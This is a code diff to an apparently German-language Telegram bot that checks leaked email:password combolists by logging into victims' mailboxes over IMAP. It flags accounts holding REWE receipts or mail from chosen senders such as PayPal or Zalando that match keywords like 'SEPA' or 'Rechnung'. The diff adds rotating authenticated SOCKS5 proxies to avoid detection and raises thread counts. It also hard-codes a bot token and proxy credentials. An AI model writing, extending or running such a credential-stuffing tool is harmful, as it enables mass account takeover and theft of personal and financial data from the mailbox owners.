@@ -6,6 +6,9 @@ import io
 import time
 import asyncio
 import logging
+import random
+import socks
+import ssl
 from email.header import decode_header
 from email.utils import parseaddr
 from concurrent.futures import ThreadPoolExecutor
@@ -29,6 +32,43 @@ except ImportError:
 # DEIN TOKEN IST HIER SCHON EINGETRAGEN:
 BOT_TOKEN = "9147312369:AAFwxL_BH0CTbot96pyhQfuARYPWZAuExoE"
 
+# DEINE PROXYS
+PROXIES = [
+    "45.38.107.97:6014:nimrboiy:etgx3yd5aq2t",
+    "198.23.243.226:6361:nimrboiy:etgx3yd5aq2t",
+    "38.154.185.97:6370:nimrboiy:etgx3yd5aq2t",
+    "191.96.254.138:6185:nimrboiy:etgx3yd5aq2t",
+    "198.46.161.42:5092:nimrboiy:etgx3yd5aq2t",
+    "64.137.10.153:5803:nimrboiy:etgx3yd5aq2t",
+    "104.164.49.38:7693:nimrboiy:etgx3yd5aq2t",
+    "23.26.71.145:5628:nimrboiy:etgx3yd5aq2t",
+    "104.239.107.47:5699:nimrboiy:etgx3yd5aq2t",
+    "23.27.208.120:5830:nimrboiy:etgx3yd5aq2t",
+]
+
+class ProxyIMAP4_SSL(imaplib.IMAP4_SSL):
+    def __init__(self, host='', port=imaplib.IMAP4_SSL_PORT, proxy_str=None, timeout=10):
+        self.proxy_str = proxy_str
+        super().__init__(host, port, timeout=timeout)
+
+    def open(self, host='', port=imaplib.IMAP4_SSL_PORT, timeout=None):
+        if self.proxy_str:
+            try:
+                ip, prt, usr, pwd = self.proxy_str.split(":")
+                s = socks.socksocket()
+                s.set_proxy(socks.SOCKS5, ip, int(prt), username=usr, password=pwd)
+                s.settimeout(timeout or 10)
+                s.connect((host, port))
+                
+                context = ssl.create_default_context()
+                self.sock = context.wrap_socket(s, server_hostname=host)
+                self.file = self.sock.makefile('rb')
+                return self.sock
+            except Exception as e:
+                raise Exception(f"Proxy Fail: {e}")
+        else:
+            return super().open(host, port, timeout)
+
 bot = Bot(token=BOT_TOKEN)
 dp = Dispatcher()
 
@@ -43,7 +83,6 @@ BAD_LOGIN_MEM = []
 NO_EBON_MEM = []
 STOP_EVENT = asyncio.Event()
 
-# Speichert den Status pro User (Chat-ID)
 USER_STATE = {}
 
 def get_imap_server(e):
@@ -117,6 +156,21 @@ def get_body_and_pdfs(msg):
         pass
     return text, pdfs
 
+def extract_pdf_text(data):
+    if not PDF_OK:
+        return ""
+    try:
+        reader = PdfReader(io.BytesIO(data))
+        full = ""
+        for page in reader.pages[:5]:
+            try:
+                full += (page.extract_text() or "") + "\n"
+            except Exception:
+                continue
+        return full
+    except Exception:
+        return ""
+
 def find_amount(text):
     if not text:
         return None
@@ -148,20 +202,15 @@ def find_amount(text):
                 continue
     return None
 
-def find_amount_pdf(data):
-    if not PDF_OK:
-        return None
-    try:
-        reader = PdfReader(io.BytesIO(data))
-        full = ""
-        for page in reader.pages[:5]:
-            try:
-                full += (page.extract_text() or "") + "\n"
-            except Exception:
-                continue
-        return find_amount(full)
-    except Exception:
-        return None
+def check_keywords(text, keywords):
+    if not keywords or keywords.lower() == "keine":
+        return True
+    text_lower = text.lower()
+    kw_list = [k.strip().lower() for k in keywords.split(",") if k.strip()]
+    for kw in kw_list:
+        if kw in text_lower:
+            return True
+    return False
 
 def try_login(imap, e, p):
     user = e.split("@")[0]
@@ -201,7 +250,7 @@ def search_uids_by_target(imap, target, checker_type):
             continue
     return list(found)
 
-def check_account(e, p, target, checker_type):
+def check_account(e, p, target, checker_type, keywords, proxy):
     if STOP_EVENT.is_set():
         return e, False, None, "STOPPED"
 
@@ -210,7 +259,7 @@ def check_account(e, p, target, checker_type):
         return e, False, None, "UNSUPPORTED"
 
     try:
-        imap = imaplib.IMAP4_SSL(server, timeout=20)
+        imap = ProxyIMAP4_SSL(server, timeout=10, proxy_str=proxy)
     except Exception:
         return e, False, None, "CONNECT"
 
@@ -248,28 +297,35 @@ def check_account(e, p, target, checker_type):
                 if typ != "OK" or not msg_data or not isinstance(msg_data[0], tuple):
                     continue
                 
+                msg = email.message_from_bytes(msg_data[0][1])
+                sender = get_sender(msg)
+                if checker_type == "rewe" and sender != "ebon@mailing.rewe.de":
+                    continue
+
+                subj = decode_str(msg.get("Subject", ""))
+                body, pdfs = get_body_and_pdfs(msg)
+                
                 if checker_type == "rewe":
-                    msg = email.message_from_bytes(msg_data[0][1])
-                    sender = get_sender(msg)
-                    if sender != "ebon@mailing.rewe.de":
-                        continue
                     found_hit = True
-                    subj = decode_str(msg.get("Subject", ""))
-                    body, pdfs = get_body_and_pdfs(msg)
                     amt = find_amount(subj + " " + body)
                     if amt is None and pdfs:
                         for pdf in pdfs:
-                            amt = find_amount_pdf(pdf)
+                            pdf_text = extract_pdf_text(pdf)
+                            amt = find_amount(pdf_text)
                             if amt is not None:
                                 break
                     if amt is not None and amt > 0:
                         latest_amount = amt
                         break
                 else:
-                    # Für Inboxer reicht der Treffer
-                    found_hit = True
-                    latest_amount = 1.0
-                    break
+                    full_text = subj + " " + body
+                    for pdf in pdfs:
+                        full_text += "\n" + extract_pdf_text(pdf)
+                        
+                    if check_keywords(full_text, keywords):
+                        found_hit = True
+                        latest_amount = 1.0
+                        break
             except Exception:
                 continue
 
@@ -290,12 +346,12 @@ def check_account(e, p, target, checker_type):
             pass
         return e, False, None, "ERR"
 
-def worker(e, p, target, checker_type):
+def worker(e, p, target, checker_type, keywords, proxy):
     if STOP_EVENT.is_set():
         return
 
     try:
-        _em, hit, data, err = check_account(e, p, target, checker_type)
+        _em, hit, data, err = check_account(e, p, target, checker_type, keywords, proxy)
     except Exception:
         STATE["checked"] += 1
         STATE["connect_err"] += 1
@@ -309,8 +365,8 @@ def worker(e, p, target, checker_type):
             line = "%s:%s | REWE eBon | %.2f EUR" % (
                 data["email"], data["password"], data["amount"])
         else:
-            line = "%s:%s | %s Hit" % (
-                data["email"], data["password"], target)
+            line = "%s:%s | Hit (%s)" % (
+                data["email"], data["password"], keywords[:20])
                 
         HITS_MEM.append(line)
         if checker_type == "rewe":
@@ -345,7 +401,7 @@ async def live_stats_loop(chat_id: int, message_id: int, checker_type: str, targ
         h, m = divmod(m, 60)
         elapsed_str = f"{h}h {m}m {s}s" if h else f"{m}m {s}s"
         
-        title = "REWE eBON" if checker_type == "rewe" else f"INBOXER: {target}"
+        title = "REWE eBON" if checker_type == "rewe" else f"INBOXER"
         
         layout = f"""
 -----------------------------
@@ -374,7 +430,7 @@ Checked: {STATE['checked']} / {STATE['total']}
 
         await asyncio.sleep(1)
 
-async def run_checker(chat_id: int, accounts: list, target: str, checker_type: str):
+async def run_checker(chat_id: int, accounts: list, target: str, checker_type: str, keywords: str):
     global STATE, RECENT_HITS, HITS_MEM, BAD_LOGIN_MEM, NO_EBON_MEM
     
     STATE.update({
@@ -393,17 +449,15 @@ async def run_checker(chat_id: int, accounts: list, target: str, checker_type: s
 
     loop = asyncio.get_running_loop()
     
-    with ThreadPoolExecutor(max_workers=10) as pool:
-        chunk_size = 20
+    with ThreadPoolExecutor(max_workers=30) as pool:
+        chunk_size = 30
         for i in range(0, len(accounts), chunk_size):
             if STOP_EVENT.is_set():
                 break
                 
             chunk = accounts[i:i + chunk_size]
-            tasks = [loop.run_in_executor(pool, worker, e, p, target, checker_type) for e, p in chunk]
+            tasks = [loop.run_in_executor(pool, worker, e, p, target, checker_type, keywords, random.choice(PROXIES)) for e, p in chunk]
             await asyncio.gather(*tasks)
-            
-            await asyncio.sleep(0.05)
 
     STATE["running"] = False
     await asyncio.sleep(1.5)
@@ -456,21 +510,29 @@ async def cmd_start(message: types.Message):
 
 @dp.callback_query(F.data == "start_rewe")
 async def cb_rewe(callback: CallbackQuery):
-    USER_STATE[callback.message.chat.id] = {"type": "rewe", "target": "ebon@mailing.rewe.de"}
+    USER_STATE[callback.message.chat.id] = {"type": "rewe", "target": "ebon@mailing.rewe.de", "keywords": "", "step": 3}
     await callback.message.edit_text("🛒 <b>REWE eBon ausgewählt.</b>\nSchicke mir jetzt deine Combolist (.txt).", parse_mode="HTML")
 
 @dp.callback_query(F.data == "start_custom")
 async def cb_custom(callback: CallbackQuery):
-    USER_STATE[callback.message.chat.id] = {"type": "custom", "target": None}
-    await callback.message.edit_text("📦 <b>Custom Inboxer ausgewählt.</b>\n\nSchreibe mir jetzt die Ziel-Email oder Domain (z.B. <code>info@service-mail.zalando.de</code> oder <code>@paypal.de</code>).", parse_mode="HTML")
+    USER_STATE[callback.message.chat.id] = {"type": "custom", "target": None, "keywords": "", "step": 1}
+    await callback.message.edit_text("📦 <b>Custom Inboxer ausgewählt (Schritt 1/2).</b>\n\nSchreibe mir jetzt die Ziel-Email oder Domain (z.B. <code>service@zalando-lounge.de</code>).", parse_mode="HTML")
 
 @dp.message(F.text & ~F.text.startswith("/"))
-async def handle_custom_target(message: types.Message):
+async def handle_custom_text(message: types.Message):
     state = USER_STATE.get(message.chat.id)
-    if state and state["type"] == "custom" and not state["target"]:
-        target = message.text.strip().lower()
-        state["target"] = target
-        await message.answer(f"🎯 Ziel gesetzt: <code>{target}</code>\nSchicke mir jetzt deine Combolist (.txt).", parse_mode="HTML")
+    if not state or state["type"] != "custom":
+        return
+        
+    if state["step"] == 1:
+        state["target"] = message.text.strip().lower()
+        state["step"] = 2
+        await message.answer(f"🎯 Ziel gesetzt: <code>{state['target']}</code>\n\n<b>Schritt 2/2:</b>\nSchreibe jetzt die Keywords, die in der Mail oder im PDF stehen müssen (z.B. <code>SEPA, Bestellung, Rechnung</code>).\n\nWenn er nur nach dem Absender suchen soll, schreibe <code>keine</code>.", parse_mode="HTML")
+        
+    elif state["step"] == 2:
+        state["keywords"] = message.text.strip()
+        state["step"] = 3
+        await message.answer(f"🔑 Keywords gesetzt: <code>{state['keywords']}</code>\n\nSchicke mir jetzt deine Combolist (.txt).", parse_mode="HTML")
 
 @dp.message(Command("stop"))
 async def cmd_stop(message: types.Message):
@@ -493,8 +555,8 @@ async def handle_document(message: types.Message):
         return
 
     state = USER_STATE.get(message.chat.id)
-    if not state or not state.get("target"):
-        await message.answer("⚠️ Bitte wähle zuerst über /start einen Checker und das Ziel aus.")
+    if not state or state.get("step") != 3:
+        await message.answer("⚠️ Bitte wähle zuerst über /start einen Checker aus und fülle die Schritte aus.")
         return
 
     await message.answer("📥 Datei empfangen, lade herunter...")
@@ -517,7 +579,7 @@ async def handle_document(message: types.Message):
         await message.answer("⚠️ Die Datei enthält keine gültigen Accounts.")
         return
 
-    asyncio.create_task(run_checker(message.chat.id, accounts, state["target"], state["type"]))
+    asyncio.create_task(run_checker(message.chat.id, accounts, state["target"], state["type"], state["keywords"]))
 
 async def health_check(request):
     return web.Response(text="Bot is running")
